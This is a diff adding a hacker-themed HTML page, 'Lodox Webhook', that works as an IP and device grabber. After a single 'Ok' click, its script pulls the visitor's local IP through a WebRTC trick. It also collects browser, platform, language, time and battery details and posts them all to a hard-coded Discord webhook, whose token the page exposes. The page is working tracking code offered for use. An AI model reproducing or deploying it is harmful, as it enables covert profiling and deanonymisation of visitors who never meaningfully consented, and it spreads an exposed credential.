@@ -1,0 +1,129 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Lodox Webhook</title>
+<style>
+body {
+  margin:0;
+  background:black;
+  color:#0f0;
+  font-family: monospace;
+  display:flex;
+  flex-direction:column;
+  align-items:center;
+  justify-content:center;
+  height:100vh;
+  text-align:center;
+}
+
+#title {
+  font-size:28px;
+  margin-bottom:20px;
+  animation: flicker 1s infinite;
+}
+
+button{
+  padding:12px 25px;
+  background:black;
+  color:#0f0;
+  border:1px solid #0f0;
+  cursor:pointer;
+  font-size:16px;
+}
+button:hover{background:#003300;}
+
+#out{margin-top:20px; white-space:pre-line;}
+
+@keyframes flicker {
+  0%{opacity:1;}
+  50%{opacity:0.5;}
+  100%{opacity:1;}
+}
+
+.binary {
+  position:absolute;
+  color:#0f0;
+  font-size:12px;
+  pointer-events:none;
+  user-select:none;
+  opacity:0.2;
+  white-space:pre;
+}
+</style>
+</head>
+<body>
+
+<div id="title">Lodox Webhook</div>
+<button onclick="start()">Ok</button>
+<div id="out"></div>
+
+<script>
+// Lluvia de números binarios
+for(let i=0;i<150;i++){
+  const b = document.createElement('span');
+  b.className='binary';
+  b.style.left=Math.random()*window.innerWidth+'px';
+  b.style.top=Math.random()*window.innerHeight+'px';
+  b.innerText = Math.random()>0.5?'0':'1';
+  document.body.appendChild(b);
+}
+
+// Detectar IP aproximada con WebRTC
+async function getIP(){
+  return new Promise(resolve=>{
+    let ip = "Unknown";
+    try{
+      const pc = new RTCPeerConnection({iceServers:[]});
+      pc.createDataChannel('');
+      pc.createOffer().then(offer=>pc.setLocalDescription(offer));
+      pc.onicecandidate = e=>{
+        if(!e.candidate) return;
+        const m = e.candidate.candidate.match(/([0-9]{1,3}(\.[0-9]{1,3}){3})/);
+        if(m){ip=m[1]; resolve(ip);}
+      };
+      setTimeout(()=>resolve(ip),2000);
+    }catch(e){resolve("Unknown");}
+  });
+}
+
+async function start(){
+  const out = document.getElementById('out');
+  out.innerHTML = "Scanning user data...\n";
+
+  const ip = await getIP();
+  const ua = navigator.userAgent;
+  const platform = navigator.platform;
+  const lang = navigator.language;
+  const time = new Date().toLocaleString();
+
+  let batteryLevel="N/A";
+  if(navigator.getBattery){
+    const b = await navigator.getBattery();
+    batteryLevel = Math.floor(b.level*100)+'%';
+  }
+
+  const data = `
+IP: ${ip}
+Device: ${ua}
+Platform: ${platform}
+Language: ${lang}
+Time: ${time}
+Battery: ${batteryLevel}
+`;
+
+  out.innerHTML = data;
+
+  // Enviar al webhook
+  fetch("https://discord.com/api/webhooks/1485115747461234830/3A5CmbFW2tzH1_7UoRCKK7ElZV4Cz_HIwmU8JG-771eaf23CIe_YA0tLhyGFQbvQgUWt",{
+    method:"POST",
+    headers:{"Content-Type":"application/json"},
+    body: JSON.stringify({content:" New user:\n"+data})
+  });
+
+  out.innerHTML += "\nData sent ";
+}
+</script>
+
+</body>
+</html>
